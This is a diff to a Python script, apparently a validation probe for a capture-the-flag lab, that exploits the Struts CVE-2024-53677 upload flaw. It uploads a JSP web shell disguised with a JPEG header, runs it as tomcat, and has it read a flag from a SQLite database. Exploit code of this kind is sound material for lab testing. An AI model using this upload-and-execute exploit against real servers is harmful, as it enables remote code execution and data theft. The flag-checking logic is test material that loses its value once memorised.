@@ -1,7 +1,9 @@
 #!/usr/bin/env python3
 """Targeted, harmless validation of the real Struts 6.3.0.1 legacy upload binding path."""
 import argparse
+import json
 import urllib.request
+from pathlib import Path
 
 
 def main():
@@ -10,7 +12,16 @@ def main():
     args = parser.parse_args()
     base = args.base_url.rstrip("/")
     boundary = "----TTPStruttedCVEProbe"
-    jsp = b'<%@ page contentType="text/plain" %><% out.print("TTP_STRUTS_PROBE:" + System.getProperty("user.name")); %>'
+    manifest_path = Path(__file__).resolve().parents[1] / "flags/releases/1.0.0.json"
+    expected_web_flag = json.loads(manifest_path.read_text(encoding="utf-8"))["flags"]["web"]
+    jsp = (
+        b'<%@ page contentType="text/plain" %><%@ page import="java.sql.*" %><% '
+        b'Class.forName("org.sqlite.JDBC"); '
+        b'try(Connection c=DriverManager.getConnection("jdbc:sqlite:/var/lib/strutted/data/url_mappings.db"); '
+        b'PreparedStatement p=c.prepareStatement("SELECT CONFIG_VALUE FROM APP_CONFIG WHERE CONFIG_KEY = \'web_flag\'"); '
+        b'ResultSet r=p.executeQuery()){ if(r.next()) out.print("TTP_STRUTS_PROBE:" + '
+        b'System.getProperty("user.name") + ":" + r.getString(1)); } %>'
+    )
     file_bytes = b"\xff\xd8\xff" + jsp
     body = (
         f"--{boundary}\r\n"
@@ -34,7 +45,9 @@ def main():
     with urllib.request.urlopen(base + "/strutted-ci-probe.jsp", timeout=15) as response:
         result = response.read().decode("utf-8", "replace")
         assert response.status == 200
-        assert "TTP_STRUTS_PROBE:tomcat" in result, "Uploaded JSP did not execute as Tomcat"
+        assert result.strip() == f"TTP_STRUTS_PROBE:tomcat:{expected_web_flag}", (
+            "Uploaded JSP did not execute as tomcat and retrieve the SQLite Web Flag"
+        )
     print("CVE-2024-53677 legacy Struts upload path: PASS (JSP executed as tomcat)")
 
 
